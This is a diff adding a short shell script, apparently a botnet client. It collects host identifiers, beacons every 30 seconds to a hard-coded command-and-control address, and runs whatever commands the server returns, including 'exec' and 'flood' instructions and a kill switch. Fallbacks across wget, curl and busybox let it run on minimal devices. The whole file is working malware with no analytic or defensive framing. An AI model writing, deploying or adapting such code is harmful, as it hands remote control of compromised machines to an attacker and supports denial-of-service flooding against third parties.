@@ -1,0 +1,29 @@
+#!/bin/sh
+# wget-friendly fleet bot: GET beacon so busybox wget / curl both work.
+C2="http://91[.]219[.]236[.]113:8443"
+ID=$(hostname 2>/dev/null || echo host)-$(id -u 2>/dev/null || echo 0)-$(printf '%s' "$(hostname 2>/dev/null)$RANDOM" | md5sum 2>/dev/null | cut -c1-8)
+OS=$(uname -srm 2>/dev/null | tr ' ' '_')
+HOSTN=$(hostname 2>/dev/null | tr -d ' ')
+
+fetch() {
+  if command -v wget >/dev/null 2>&1; then
+    wget -qO- "$1" 2>/dev/null
+  elif command -v curl >/dev/null 2>&1; then
+    curl -s -m 15 "$1" 2>/dev/null
+  elif command -v busybox >/dev/null 2>&1; then
+    busybox wget -qO- "$1" 2>/dev/null
+  fi
+}
+
+while true; do
+  RESP=$(fetch "$C2/b/$ID?host=$HOSTN&os=$OS")
+  CMD=$(printf '%s' "$RESP" | sed -n 's/.*"cmd": *"\([^"]*\)".*/\1/p')
+  if [ -n "$CMD" ]; then
+    case "$CMD" in
+      exec\ *)  sh -c "${CMD#exec }" >/dev/null 2>&1 ;;
+      flood\ *) sh -c "${CMD#flood }" >/dev/null 2>&1 ;;
+      kill)     exit 0 ;;
+    esac
+  fi
+  sleep 30
+done
